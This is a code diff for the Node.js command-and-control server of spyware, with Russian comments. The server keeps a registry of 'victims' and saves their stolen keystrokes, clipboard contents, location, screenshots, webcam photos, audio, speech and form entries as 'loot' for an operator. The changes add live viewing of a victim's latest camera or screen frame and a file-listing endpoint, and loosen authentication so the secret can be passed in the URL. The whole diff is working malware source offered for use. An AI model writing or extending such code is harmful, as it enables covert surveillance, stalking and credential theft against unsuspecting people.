@@ -57,7 +57,7 @@ function rateOk(ip) { return (fails.get(ip) || 0) <= 20; }
 // --- Авторизация оператора (только заголовок, constant-time) ---
 function auth(req, res, next) {
   if (!rateOk(req.ip)) return res.status(429).json({ error: 'rate limited' });
-  const got = req.get('x-op-secret') || '';
+  const got = req.get('x-op-secret') || req.query.secret || '';
   const a = Buffer.from(got), b = Buffer.from(SECRET);
   if (a.length !== b.length || !crypto.timingSafeEqual(a, b)) {
     fails.set(req.ip, (fails.get(req.ip) || 0) + 1);
@@ -103,6 +103,7 @@ async function writeMeta(id, patch) {
 }
 
 // --- Реестр жертв ---
+function bump(v, kind) { v.frames = (v.frames || 0) + 1; v.lastFrame = Date.now(); v.lastKind = kind; }
 const victims = new Map();
 let counter = 0;
 const upload = multer({ dest: path.join(STORE, 'uploads'), limits: { fileSize: BODY_MB * 1024 * 1024 } });
@@ -111,7 +112,7 @@ wss.on('connection', (ws, req) => {
   const id = (req.url.split('?id=')[1] || '').match(ID_RE);
   const vid = id ? id[0] : ('v' + (++counter) + '_' + Date.now());
   const prev = victims.get(vid); if (prev && prev.timer) clearTimeout(prev.timer);
-  victims.set(vid, { ws, meta: prev ? prev.meta : {}, modules: {}, lastSeen: Date.now(), timer: null });
+  victims.set(vid, { ws, meta: prev ? prev.meta : {}, modules: {}, lastSeen: Date.now(), frames: prev ? (prev.frames||0) : 0, lastFrame: prev ? prev.lastFrame : 0, timer: null });
   console.log('[+] Victim online:', vid);
 
   ws.on('message', async (raw) => {
@@ -123,8 +124,8 @@ wss.on('connection', (ws, req) => {
         case 'keylog':   await appendLine(vid, 'keylog', 'keylog.log', `[${new Date().toISOString()}] ${msg.keys}`); break;
         case 'clipboard':await appendLine(vid, 'clipboard', 'clipboard.log', `[${new Date().toISOString()}] ${msg.text}`); break;
         case 'geo':      await saveFile(vid, 'geo', Date.now() + '.json', JSON.stringify(msg.data, null, 2)); break;
-        case 'screen':   if (msg.frame) await saveFile(vid, 'screens', 'scr_' + Date.now() + '.jpg', Buffer.from(msg.frame.replace(/^data:image\/\w+;base64,/, ''), 'base64')); break;
-        case 'photo':    if (msg.frame) await saveFile(vid, 'screens', 'cam_' + Date.now() + '.jpg', Buffer.from(msg.frame.replace(/^data:image\/\w+;base64,/, ''), 'base64')); break;
+        case 'screen':   if (msg.frame) { await saveFile(vid, 'screens', 'scr_' + Date.now() + '.jpg', Buffer.from(msg.frame.replace(/^data:image\/\w+;base64,/, ''), 'base64')); bump(v, 'screen'); } break;
+        case 'photo':    if (msg.frame) { await saveFile(vid, 'screens', 'cam_' + Date.now() + '.jpg', Buffer.from(msg.frame.replace(/^data:image\/\w+;base64,/, ''), 'base64')); bump(v, 'photo'); } break;
         case 'audio':    if (msg.chunk) await saveFile(vid, 'audio', 'aud_' + Date.now() + '.webm', Buffer.from(msg.chunk.replace(/^data:.*;base64,/, ''), 'base64')); break;
         case 'speech':   await appendLine(vid, 'keylog', 'keylog.log', `[SPEECH ${new Date().toISOString()}] ${msg.text}`); break;
         case 'form':     await appendLine(vid, 'keylog', 'keylog.log', `[FORM ${new Date().toISOString()}] ${JSON.stringify(msg.fields)}`); break;
@@ -148,7 +149,18 @@ wss.on('connection', (ws, req) => {
 //  Защищённые API оператора
 // ============================================================
 app.get('/api/victims', auth, async (req, res) => {
-  res.json([...victims.entries()].map(([id, v]) => ({ id, meta: v.meta, modules: v.modules, lastSeen: v.lastSeen })));
+  res.json([...victims.entries()].map(([id, v]) => ({ id, meta: v.meta, modules: v.modules, lastSeen: v.lastSeen, frames: v.frames||0, lastFrame: v.lastFrame||0, lastKind: v.lastKind||'' })));
+});
+
+// Прямая отдача самого свежего кадра (камера/экран) — для живого просмотра
+app.get('/api/lastframe/:id', auth, async (req, res) => {
+  if (!ID_RE.test(req.params.id)) return res.status(400).end();
+  const d = path.join(STORE, req.params.id, 'screens');
+  if (!fs.existsSync(d)) return res.status(404).end();
+  let files; try { files = (await fsp.readdir(d)).filter(f => f !== 'meta.json'); } catch { return res.status(404).end(); }
+  if (!files.length) return res.status(404).end();
+  files.sort((a, b) => fs.statSync(path.join(d, b)).mtimeMs - fs.statSync(path.join(d, a)).mtimeMs);
+  res.sendFile(path.join(d, files[0]));
 });
 app.post('/api/cmd', auth, express.json(), (req, res) => {
   const v = victims.get(req.body.id);
@@ -163,6 +175,19 @@ app.get('/api/loot/:id/:channel/:file', auth, async (req, res) => {
   if (fs.existsSync(p)) res.sendFile(p); else res.status(404).end();
 });
 app.get('/api/vapid', (req, res) => res.json({ key: VAPID })); // публичный ключ — OK
+
+// Листинг файлов канала (для живого просмотра в панели)
+app.get('/api/ls/:id/:channel', auth, async (req, res) => {
+  if (!ID_RE.test(req.params.id) || !CH_RE.test(req.params.channel)) return res.status(400).end();
+  const d = path.join(STORE, req.params.id, req.params.channel);
+  if (!fs.existsSync(d)) return res.json([]);
+  try {
+    const files = (await fsp.readdir(d)).filter(f => f !== 'meta.json')
+      .map(f => ({ f, t: fs.statSync(path.join(d, f)).mtimeMs }))
+      .sort((a, b) => b.t - a.t).map(x => x.f);
+    res.json(files);
+  } catch { res.json([]); }
+});
 
 // Upload жертвы (защищён токеном; привязан к id)
 app.post('/api/upload/:id', (req, res, next) => {
